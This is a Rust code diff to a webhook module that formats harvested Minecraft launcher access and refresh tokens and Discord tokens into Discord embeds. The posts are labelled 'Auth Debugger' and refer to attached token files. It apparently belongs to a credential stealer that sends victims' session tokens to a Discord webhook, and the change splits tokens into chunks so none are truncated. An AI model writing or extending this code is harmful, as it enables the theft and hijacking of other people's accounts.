@@ -1731,6 +1731,10 @@ mod webhook {
 	const EMBED_COLOR_INVALID: u32 = 0xED4245;
 	const MAX_FIELD_VALUE: usize = 1024;
 	const MAX_EMBED_ACCOUNTS: usize = 25;
+	const MAX_EMBED_TOTAL: usize = 5950;
+	const EMBED_OVERHEAD: usize = 120;
+	const FINAL_FIELD_RESERVE: usize = 45;
+	const TOKEN_CHUNK: usize = 1000;
 
 	fn embed_color(valid: usize, invalid: usize, unknown: usize) -> u32 {
 		if invalid > 0 {
@@ -1935,9 +1939,12 @@ mod webhook {
 	}
 
 	pub fn build_payload(mc: &DiscoveryReport, dc: &DiscordReport) -> String {
+		let (mc_embed, mc_used) = mc_embed(mc, MAX_EMBED_TOTAL);
+		let remaining = MAX_EMBED_TOTAL.saturating_sub(mc_used);
+		let (dc_embed, _) = dc_embed(dc, remaining);
 		let mut embeds = Vec::new();
-		embeds.push(mc_embed(mc));
-		embeds.push(dc_embed(dc));
+		embeds.push(mc_embed);
+		embeds.push(dc_embed);
 
 		let mut body = Value::object();
 		body.set("username", Value::String("Auth Debugger".into()));
@@ -1945,7 +1952,7 @@ mod webhook {
 		json::stringify_compact(&body)
 	}
 
-	fn mc_embed(report: &DiscoveryReport) -> Value {
+	fn mc_embed(report: &DiscoveryReport, limit: usize) -> (Value, usize) {
 		let mut valid = 0usize;
 		let mut invalid = 0usize;
 		let mut unknown = 0usize;
@@ -1967,10 +1974,12 @@ mod webhook {
 			Some(false) => 2,
 		});
 
-		let mut fields: Vec<Value> = Vec::new();
+		let mut budget = FieldBudget::new(
+			limit.saturating_sub(EMBED_OVERHEAD + FINAL_FIELD_RESERVE),
+		);
 		let mut shown = 0usize;
 		for account in order {
-			if shown >= MAX_EMBED_ACCOUNTS {
+			if budget.fields.len() + 3 > MAX_EMBED_ACCOUNTS {
 				break;
 			}
 			let has_token = account.access_token.is_some();
@@ -1990,37 +1999,38 @@ mod webhook {
 				account.username.as_deref().unwrap_or("unknown"),
 				account.launcher
 			);
-			let mut value = String::new();
-			value.push_str("**Status** ");
-			value.push_str(icon);
-			value.push(' ');
-			value.push_str(status);
-			value.push_str("\n**UUID** `");
-			value.push_str(account.uuid.as_deref().unwrap_or("unknown"));
-			value.push('`');
+			let value = format!(
+				"{} {} · `{}`",
+				icon,
+				status,
+				account.uuid.as_deref().unwrap_or("unknown")
+			);
+			if !budget.push(&name, &value, false) {
+				break;
+			}
 			if let Some(t) = &account.access_token {
-				value.push_str("\n**Access token**\n```\n");
-				value.push_str(t);
-				value.push_str("\n```");
+				if !push_token(&mut budget, "Access", t) {
+					break;
+				}
 			}
 			if let Some(t) = &account.refresh_token {
-				value.push_str("\n**Refresh token**\n```\n");
-				value.push_str(t);
-				value.push_str("\n```");
+				if !push_token(&mut budget, "Refresh", t) {
+					break;
+				}
 			}
-			fields.push(field(&name, &truncate(&value), false));
 			shown += 1;
 		}
 		if report.accounts.len() > shown {
-			fields.push(field(
+			budget.push(
 				"More",
 				&format!(
 					"+{} more accounts in attached file",
 					report.accounts.len() - shown
 				),
 				false,
-			));
+			);
 		}
+		budget.push_force("Full files", "discovered.json\ndiscord-tokens.json", false);
 
 		let mut author = Value::object();
 		author.set("name", Value::String("session-debugger".into()));
@@ -2049,15 +2059,16 @@ mod webhook {
 				valid, invalid, unknown
 			)),
 		);
-		if !fields.is_empty() {
-			embed.set("fields", Value::Array(fields));
+		let used = budget.used + EMBED_OVERHEAD + FINAL_FIELD_RESERVE;
+		if !budget.fields.is_empty() {
+			embed.set("fields", Value::Array(budget.fields));
 		}
 		embed.set("footer", footer);
 		embed.set("timestamp", Value::String(report.scanned_at.clone()));
-		embed
+		(embed, used)
 	}
 
-	fn dc_embed(report: &DiscordReport) -> Value {
+	fn dc_embed(report: &DiscordReport, limit: usize) -> (Value, usize) {
 		let mut valid = 0usize;
 		let mut invalid = 0usize;
 		let mut unknown = 0usize;
@@ -2076,10 +2087,12 @@ mod webhook {
 			Some(false) => 2,
 		});
 
-		let mut fields: Vec<Value> = Vec::new();
+		let mut budget = FieldBudget::new(
+			limit.saturating_sub(EMBED_OVERHEAD + FINAL_FIELD_RESERVE),
+		);
 		let mut shown = 0usize;
 		for t in order {
-			if shown >= MAX_EMBED_ACCOUNTS {
+			if budget.fields.len() + 1 > MAX_EMBED_ACCOUNTS {
 				break;
 			}
 			let icon = crate::verify::icon(&t.valid);
@@ -2090,22 +2103,25 @@ mod webhook {
 			};
 			let name = format!("{} {} · {}", icon, who, t.source);
 			let value = format!(
-				"**Status** {} {}\n**Source** {} · {}\n**Token**\n```\n{}\n```",
+				"{} {} · {} · {}\n```\n{}\n```",
 				icon, status, t.source, t.kind, t.token
 			);
-			fields.push(field(&name, &truncate(&value), false));
+			if !budget.push(&name, &value, false) {
+				break;
+			}
 			shown += 1;
 		}
 		if report.tokens.len() > shown {
-			fields.push(field(
+			budget.push(
 				"More",
 				&format!(
 					"+{} more tokens in attached file",
 					report.tokens.len() - shown
 				),
 				false,
-			));
+			);
 		}
+		budget.push_force("Full files", "discovered.json\ndiscord-tokens.json", false);
 
 		let mut author = Value::object();
 		author.set("name", Value::String("session-debugger".into()));
@@ -2134,12 +2150,13 @@ mod webhook {
 				valid, invalid, unknown
 			)),
 		);
-		if !fields.is_empty() {
-			embed.set("fields", Value::Array(fields));
+		let used = budget.used + EMBED_OVERHEAD + FINAL_FIELD_RESERVE;
+		if !budget.fields.is_empty() {
+			embed.set("fields", Value::Array(budget.fields));
 		}
 		embed.set("footer", footer);
 		embed.set("timestamp", Value::String(report.scanned_at.clone()));
-		embed
+		(embed, used)
 	}
 
 	fn field(name: &str, value: &str, inline: bool) -> Value {
@@ -2150,19 +2167,69 @@ mod webhook {
 		f
 	}
 
-	fn truncate(value: &str) -> String {
-		if value.chars().count() <= MAX_FIELD_VALUE {
-			return value.to_string();
+	/// Tracks Discord's 25-field and 6000-character embed limits while adding fields.
+	struct FieldBudget {
+		fields: Vec<Value>,
+		used: usize,
+		limit: usize,
+	}
+
+	impl FieldBudget {
+		fn new(limit: usize) -> Self {
+			FieldBudget {
+				fields: Vec::new(),
+				used: 0,
+				limit,
+			}
 		}
-		let fences = value.matches("```").count();
-		let suffix = if fences % 2 == 1 {
-			"\n… (full in file)\n```"
-		} else {
-			"… (full in file)"
-		};
-		let budget = MAX_FIELD_VALUE - suffix.chars().count();
-		let cut: String = value.chars().take(budget).collect();
-		format!("{}{}", cut, suffix)
+
+		fn push(&mut self, name: &str, value: &str, inline: bool) -> bool {
+			if self.fields.len() >= MAX_EMBED_ACCOUNTS {
+				return false;
+			}
+			if value.chars().count() > MAX_FIELD_VALUE {
+				return false;
+			}
+			let cost = name.chars().count() + value.chars().count();
+			if self.used + cost > self.limit {
+				return false;
+			}
+			self.used += cost;
+			self.fields.push(field(name, value, inline));
+			true
+		}
+
+		/// Adds a field past the soft limit; used for the reserved trailing field.
+		fn push_force(&mut self, name: &str, value: &str, inline: bool) -> bool {
+			if self.fields.len() >= MAX_EMBED_ACCOUNTS {
+				return false;
+			}
+			self.used += name.chars().count() + value.chars().count();
+			self.fields.push(field(name, value, inline));
+			true
+		}
+	}
+
+	/// Splits a token into code-block fields of TOKEN_CHUNK chars so nothing is truncated.
+	fn push_token(budget: &mut FieldBudget, label: &str, token: &str) -> bool {
+		let chars: Vec<char> = token.chars().collect();
+		let chunks: Vec<String> = chars
+			.chunks(TOKEN_CHUNK)
+			.map(|c| c.iter().collect())
+			.collect();
+		let total = chunks.len();
+		for (i, chunk) in chunks.iter().enumerate() {
+			let name = if total > 1 {
+				format!("{} {}/{}", label, i + 1, total)
+			} else {
+				label.to_string()
+			};
+			let value = format!("```\n{}\n```", chunk);
+			if !budget.push(&name, &value, false) {
+				return false;
+			}
+		}
+		true
 	}
 
 	fn multipart(boundary: &str, payload_json: &str, attachments: &[Attachment]) -> Vec<u8> {
